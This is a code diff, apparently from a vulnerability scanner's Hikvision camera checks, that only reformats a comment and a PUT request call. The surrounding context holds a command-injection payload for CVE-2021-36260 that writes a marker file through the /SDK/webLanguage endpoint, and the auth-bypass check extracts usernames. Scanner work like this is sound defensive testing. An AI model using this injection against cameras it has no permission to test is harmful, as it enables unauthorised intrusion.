@@ -44,7 +44,7 @@ async def hikvision_auth_bypass(ctx: CheckContext) -> list[Finding]:
                     extra={"users": _usernames(body)} if "<userName>" in body else {},
                 )
             )
-            return out                     # one confirmed path is proof enough
+            return out  # one confirmed path is proof enough
     return out
 
 
@@ -152,7 +152,9 @@ async def hikvision_cve_2021_36260(ctx: CheckContext) -> list[Finding]:
             f"<language>$(echo {marker} > webLib/{marker}.txt)</language>"
         )
         resp = await ctx.probe.request(
-            "PUT", base + "/SDK/webLanguage", content=payload.encode(),
+            "PUT",
+            base + "/SDK/webLanguage",
+            content=payload.encode(),
             headers={"Content-Type": "application/xml"},
         )
         if resp is None:
